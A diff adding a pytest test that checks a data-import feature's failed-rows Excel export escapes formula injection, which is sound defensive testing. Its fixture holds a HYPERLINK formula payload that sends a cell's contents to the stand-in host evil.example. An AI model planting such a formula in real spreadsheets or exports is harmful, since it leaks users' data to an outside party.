@@ -251,6 +251,24 @@ async def test_failed_rows_xlsx(ctx, target):
 
 
 @pytest.mark.asyncio
+async def test_failed_rows_xlsx_escapes_formulas(ctx, target):
+    """Cells of an untrusted file must not turn into live formulas in Excel."""
+    from grunt.document.api import documents
+
+    payload = '=HYPERLINK("https://evil.example/?d="&A1,"x")'
+    csv = f'Title,Amount\n"{payload.replace(chr(34), chr(34) * 2)}",abc\n'
+    name = await _import(ctx, csv.encode(), mapping={"Title": "title", "Amount": "amount"})
+    await _run(ctx, name)
+    di = await documents.get_doc_instance("DataImport", name)
+    content, _filename = await di.failed_rows_xlsx()
+    ws = openpyxl.load_workbook(io.BytesIO(content)).active
+    assert ws is not None
+    cell = ws.cell(row=2, column=1)
+    assert cell.data_type == "s"
+    assert cell.value == "'" + payload
+
+
+@pytest.mark.asyncio
 async def test_mute_notifications_skips_webhooks_and_rules(ctx, target, monkeypatch):
     from grunt import core_events
     from grunt.webhook.service import webhook_service
